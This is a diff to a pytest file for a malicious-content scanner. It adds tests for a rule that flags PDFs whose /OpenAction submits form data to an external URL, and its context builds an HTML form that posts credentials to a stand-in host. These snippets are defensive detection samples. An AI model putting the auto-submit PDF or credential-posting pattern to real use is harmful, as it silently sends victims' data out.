@@ -20,6 +20,9 @@ CASES = json.loads((Path(__file__).parent / "fixtures/multiformat_tokens.json").
 
 def fixture(rid, markers, codec="utf-8"):
     prefix = b""
+    if rid == "Aegis_PDF_ExternalSubmit":
+        action, submit, target = [m if m in markers else "" for m in CASES[rid]]
+        return f"%PDF-1.4\n{action} << {submit} {target} >>".encode(codec)
     if rid == "Aegis_HTML_CredentialPost":
         form, password, action, method, decode, redirect = [m if m in markers else "" for m in CASES[rid]]
         return (f'{form} {action}example.invalid" {method}><input {password}></form>'
@@ -42,6 +45,20 @@ def matches(engine, data):
     result = engine.scan(data)
     assert result["status"] in {"matched", "no_match"}
     return {item["rule_id"] for item in result["evidence"]}
+
+
+@pytest.mark.parametrize("body,expected", [
+    ("/OpenAction << /S /SubmitForm /F (http://example.invalid/form) >>", True),
+    ("/OpenAction 5 0 R << /F(https://example.invalid)/S/SubmitForm >>", True),
+    ("/OpenAction << /S /SubmitForm >> << /F (https://example.invalid/) >>", False),
+    ("/OpenAction << /S /SubmitForm /URI (https://example.invalid/) >>", False),
+    ("/OpenAction << /S /SubmitForm /F (local.pdf) >>", False),
+    ("/OpenAction << /S /SubmitFormExtra /F (https://example.invalid/) >>", False),
+    ("/OpenActionX << /S /SubmitForm /F (https://example.invalid/) >>", False),
+])
+def test_pdf_external_submit_target(engine, body, expected):
+    hits = matches(engine, b"%PDF-1.4\n" + body.encode())
+    assert ("Aegis_PDF_ExternalSubmit" in hits) is expected
 
 
 def test_explicit_profile_and_no_sigma_changes(engine, monkeypatch):
